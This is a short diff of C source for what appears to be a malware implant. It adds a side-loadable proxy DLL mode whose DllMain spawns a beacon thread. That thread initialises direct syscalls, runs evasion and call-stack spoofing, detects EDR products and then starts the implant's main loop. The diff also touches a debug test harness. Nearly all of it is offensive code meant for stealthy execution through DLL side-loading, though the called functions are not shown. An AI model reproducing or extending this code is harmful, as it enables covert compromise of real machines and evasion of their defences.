@@ -50,9 +50,37 @@ static VOID BuildConfig(PIMPLANT_CONFIG pConfig) {
 }
 
 // =============================================
+// DLL MODE: side-loadable proxy DLL (DllMain entry)
+// =============================================
+#ifdef DLL_MODE
+
+static DWORD WINAPI BeaconThread(LPVOID lpParam) {
+    (void)lpParam;
+    InitializeNtSyscalls();
+    ImplantHeapInit();
+    RunAllEvasion();
+    InitCallStackSpoofing();
+    DetectEdr();
+
+    IMPLANT_CONFIG config;
+    BuildConfig(&config);
+    ImplantMain(&config);
+    return 0;
+}
+
+BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
+    (void)hinstDLL; (void)lpvReserved;
+    if (fdwReason == DLL_PROCESS_ATTACH) {
+        DisableThreadLibraryCalls(hinstDLL);
+        CreateThread(NULL, 0, BeaconThread, NULL, 0, NULL);
+    }
+    return TRUE;
+}
+
+// =============================================
 // DEBUG MODE: Test harness with verbose output
 // =============================================
-#ifdef DEBUG_MODE
+#elif defined(DEBUG_MODE)
 
 static BOOL TestApiHashing(VOID) {
     printf("[*] Phase 1: API Hashing\n");
